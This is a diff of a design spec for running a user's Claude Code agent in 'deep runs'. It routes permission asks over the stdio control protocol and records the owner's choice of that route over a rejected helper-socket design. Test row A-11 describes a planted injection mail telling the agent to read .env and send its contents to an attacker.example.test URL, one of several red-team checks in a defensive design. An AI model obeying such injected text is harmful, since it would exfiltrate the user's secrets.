@@ -1,7 +1,9 @@
 # Deep runs: the trial (deep reply drafts in the user's own Claude Code)
 
-**Status:** draft, for the owner's approval in his own words. The owner answered the first plan's
-questions on 6 December 2026 (section 12) and asked for the strongest process: "a very important
+**Status:** draft, ready for approval. The 0.3 coordinator relayed the owner's "Approve the plan"
+(6 December 2026, after the terms sentence of section 12); it is marked approved once he confirms
+it in his own words. The owner answered the first plan's questions on 6 December 2026 (section 12)
+and asked for the strongest process: "a very important
 feature that we will be using in a lot of places". Two rounds of architect and critic passes in
 clean contexts (section 14). No code before approval, and none scheduled: the trial is built after
 0.3's work, when the owner says so (section 11).
@@ -111,7 +113,7 @@ Settings) and does not rewrite it.
   call reaches HyperMe as an ask, and `decide` answers it without a card: allowed when clean,
   refused (shown under Refused) when the query or address carries 20 or more characters of the
   thread, a secret-scan pattern, or 20 or more characters of a file or tool output the run has
-  read. What the run has read is kept in memory for the run only (R-37). If the chosen ask route
+  read. What the run has read is kept in memory for the run only (R-37). If the control protocol
   cannot see web calls as asks (A-19), web stays allowed as before and the stop rule of section 9
   is the guard.
 - **R-17.** Anything the read list does not allow and the deny list does not refuse is an **unknown
@@ -132,13 +134,12 @@ Settings) and does not rewrite it.
 
 ### Asks: the question card (owner, 6 December 2026)
 
-- **R-21.** The agent's asks reach HyperMe while the run waits, by the route of Q-2 (section 12):
-  **(b)**, proposed after the research of section 5, `--permission-prompt-tool stdio` with Claude
-  Code's control protocol on the run's own standard input and output (`control_request` with
-  subtype `can_use_tool`, answered by a `control_response` with the same `request_id`), exactly as
-  Anthropic's own Agent SDK does it; or **(a)**, the owner's first choice, a helper HyperMe starts
-  for the run behind `--permission-prompt-tool mcp__<server>__<tool>`. The adapter answers by
-  request id, `respond(request_id, Decision)`, so the route is hidden from the rest. A question
+- **R-21.** The agent's asks reach HyperMe while the run waits through `--permission-prompt-tool
+  stdio` and Claude Code's control protocol on the run's own standard input and output
+  (`control_request` with subtype `can_use_tool`, answered by a `control_response` with the same
+  `request_id`), exactly as Anthropic's own Agent SDK does it (the owner's answer to Q-2: route
+  (b); no helper process, no socket). The adapter answers by request id, `respond(request_id,
+  Decision)`. A question
   (AskUserQuestion) arrives as a `can_use_tool` request for that tool and is answered with
   `allow` and the answers in `updatedInput`.
 - **R-22.** Every ask gets exactly one answer: on a key, on Esc, on the timeout, when the run is
@@ -408,7 +409,7 @@ and BSD code may be borrowed (recorded in `NOTICE.md` if it is); the rest was re
 and what the largest Rust wrapper uses in production, so a change to it would break Anthropic's
 SDKs too. Route (a) is a documented flag but the less common pattern, needs an extra process and a
 socket, and may not carry questions at all, so it could end up needing (b) anyway. Hence the
-proposal in Q-2 to use (b), with the guards of section 7 (golden fixtures, a tested version range,
+owner's choice in Q-2 of (b), with the guards of section 7 (golden fixtures, a tested version range,
 failing closed). vibe-kanban's handling of a missing `tool_use_id` (allowed with a warning) is not
 followed: HyperMe refuses such an ask (R-22).
 
@@ -471,16 +472,11 @@ plus the injection mails), tries each threat row above; each attempt and its out
 - **`RunSpec` is not tied to the task kind**; the result schema is per kind, so call summaries and
   Chat add to it. For Codex in 0.4, `decide`'s table also produces `enabled_tools` and
   `disabled_tools` before the run, since `exec` sends no asks.
-- **Route (b)** (proposed) mirrors the Python SDK's control handling (MIT) and is parsed against
-  golden fixtures recorded in Part A (A-15), so a change in the wire format fails a test, not a
-  run. **Route (a)** is a helper process the agent starts for the
-  run (a HyperMe subcommand serving the one MCP tool over stdio) that passes each ask to the app
-  over a private connection opened for that run only: a Unix socket with a random name in a folder
-  only the user can read, closed at the run's end. The helper proves itself with a per-run random
-  token, which reaches it through the run's MCP config file (mode 0600, in that folder, deleted at
-  the run's end), never the command line. The app refuses a connection without the right token or
-  from another user, and accepts one connection only. Either sits behind
-  `respond(request_id, …)`.
+- **The ask route (b)** mirrors the Python Agent SDK's control handling (MIT; recorded in
+  `NOTICE.md` if code is borrowed) and is parsed against golden fixtures recorded in Part A
+  (A-15), so a change in the wire format fails a test, not a run. With the tested version range
+  (R-12) and failing closed (below), it is the owner's chosen route. The rejected helper route is
+  in the appendix.
 - **Fail closed.** An ask the adapter cannot parse, an unknown subtype and a version outside the
   range refuse; a stream line that cannot be parsed stops the run.
 - If HyperMe crashes during a run, the agent's group lives on (macOS has no parent-death signal);
@@ -507,13 +503,13 @@ under that prefix, as a claude.ai connector; otherwise that case is recorded as 
 | A-10 | `claude --desktop --resume <id>` opens a kept run | yes or no |
 | A-11 | The injection mail asks to read `.env` and fetch `https://attacker.example.test/?q=<what it read>` | the read refused; any fetch shown live and under Sources |
 | A-12 | A managed-settings allow rule still applies under `--restricted` | recorded |
-| A-13 | AskUserQuestion reaches the host by the chosen route, and answers reach the agent | yes |
+| A-13 | AskUserQuestion reaches HyperMe as a `can_use_tool` request, and answers in `updatedInput` reach the agent | yes |
 | A-14 | What `--max-budget-usd` and `total_cost_usd` mean on a plan login | recorded |
-| A-15 | The chosen ask route: requests arrive with an id, the run waits, allow and deny honoured; for (b), the messages recorded as golden fixtures | yes |
+| A-15 | The control protocol: requests arrive with an id, the run waits, allow and deny honoured; the messages recorded as golden fixtures | yes |
 | A-16 | A call the deny list matches never becomes an ask | none seen |
 | A-17 | An ask carries the tool's server, name and full arguments | recorded |
 | A-18 | A symbolic link inside the project that points outside it, and one that points at the fixture `.env`: Read, Grep and Glob through each | all refused; no content of either target anywhere |
-| A-19 | WebSearch and WebFetch, not on the allow list, arrive as asks by the chosen route | yes, or web falls back to the stop rule (R-14a) |
+| A-19 | WebSearch and WebFetch, not on the allow list, arrive as asks over the control protocol | yes, or web falls back to the stop rule (R-14a) |
 
 (A-7 of the first plan, server hints in permission requests, is dropped: the docs show none.)
 
@@ -601,11 +597,10 @@ coordinator:
 - **Q-1b. Tools HyperMe can't tell only read:** allowed with the A key, against the recommendation
   to refuse them; every guard kept (R-24 to R-31: never Enter, not when the arguments carry mail
   words or were cut, the 500 ms guard, the cap).
-- **Q-2. How asks reach the card:** the small helper (a), unless research into how well-known
-  open-source projects wrap Claude Code finds a better established pattern. The research (section
-  5) found one: **proposed, for his word: route (b)**, the way Anthropic's own Agent SDK and the
-  largest Rust wrapper take asks, on the run's own input and output, with no helper process and no
-  socket. Until he answers, (a) stands.
+- **Q-2. How asks reach the card:** first the small helper (a), unless research found a better
+  established pattern. The research (section 5) found route (b), the way Anthropic's own Agent SDK
+  and the largest Rust wrapper take asks, and he chose it: the stdio permission prompt, with golden
+  fixtures, a tested version range, failing closed, and no helper or socket (R-21).
 - **Q-3. Card limits:** as written.
 - **Q-4. The card's words:** as written.
 
@@ -683,10 +678,21 @@ The General Coordinator's build-path check (6 December 2026) passed the spec and
 Q-0 and own projects only (R-2a, an invented personal example in section 1); Q-1 split, with
 recommendations for every question and the terms sentence (section 12); web calls through
 `decide` (R-14a, AC-50a to AC-50c, A-19); symbolic links (R-17, AC-50d, A-18 in the gate); more
-secret patterns and a project's own (R-15, AC-50e); a token for route (a)'s connection (section 7);
+secret patterns and a project's own (R-15, AC-50e); a token for route (a)'s connection (since rejected with route (a); appendix);
 budgets (R-41, R-42, AC-51a); and ending a leftover run after a crash (R-43, AC-50f). All done.
 
 Added after round 2 at the coordinators' request: the card builds on #561's (section 5), which
 lands first, with two reviews for key-taking code; deep runs stay off spec 560's provider layer
 (R-3); the security review and red-team pass (section 6); the pre-mortem (section 10); the docs
 check of section 5, which dropped A-7 (no server hints in asks) and made the ask route Q-2.
+
+## Appendix: rejected
+
+- **Route (a), a helper process for asks** (rejected by the owner's answer to Q-2, 6 December
+  2026). A HyperMe subcommand, started by the agent for the run as a stdio MCP server behind
+  `--permission-prompt-tool mcp__<server>__<tool>`, would have passed each ask to the app over a
+  Unix socket opened for that run only (a random name in a folder only the user can read, a
+  per-run token handed over in a mode-0600 MCP config file and never on the command line, one
+  connection, other users refused, closed at the run's end). Rejected because route (b) is the
+  established pattern (section 5), needs no extra process or socket, and carries questions, which
+  this route might not.
